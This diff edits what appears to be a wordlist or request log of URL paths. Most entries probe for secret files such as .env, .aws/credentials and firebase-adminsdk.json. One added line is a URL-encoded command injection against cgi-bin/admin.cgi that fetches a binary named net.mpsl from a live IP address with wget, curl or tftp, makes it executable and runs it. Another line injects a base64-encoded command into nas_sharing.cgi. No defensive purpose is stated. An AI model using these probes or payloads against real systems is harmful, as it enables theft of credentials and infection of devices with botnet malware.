@@ -7,9 +7,9 @@ robots.txt
 .env.bak
 .env.local
 app/.env
-.env.save
 get
 ip.cypher.rest:443
+.env.save
 api/.env
 .aws/credentials
 .env.dev
@@ -625,6 +625,7 @@ deployment.yaml
 docker/app/.env
 firebase-adminsdk.json
 i.php
+index.htm
 kyc/.env
 laravel/core/.env
 new/.env.local
@@ -706,7 +707,6 @@ iam/login
 inc/config.php
 includes/config.php
 index.do
-index.htm
 jira/secure/Dashboard.jspa
 jsp/index.jsp
 lab/.env
@@ -4241,6 +4241,7 @@ cert.pem?v=18e6211c771c1705
 cert.zip
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
+cgi-bin/admin.cgi?Command=sysCommand&Cmd=cd%20%2Ftmp%3B%20rm%20-f%20net.mpsl%3B%20wget%20-q%20-O%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20busybox%20wget%20-q%20-O%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20curl%20-s%20-o%20net.mpsl%20http%3A%2F%2F160.119.66.206%2Fbins%2Fnet.mpsl%20%7C%7C%20tftp%20-g%20-r%20net.mpsl%20160.119.66.206%3B%20chmod%20777%20net.mpsl%3B%20.%2Fnet.mpsl%20tlsq
 cgi-bin/cstecgi.cgi
 cgi-bin/luci/
 cgi-bin/nas_sharing.cgi?user=messagebus&passwd=&cmd=15&system=aWQ=
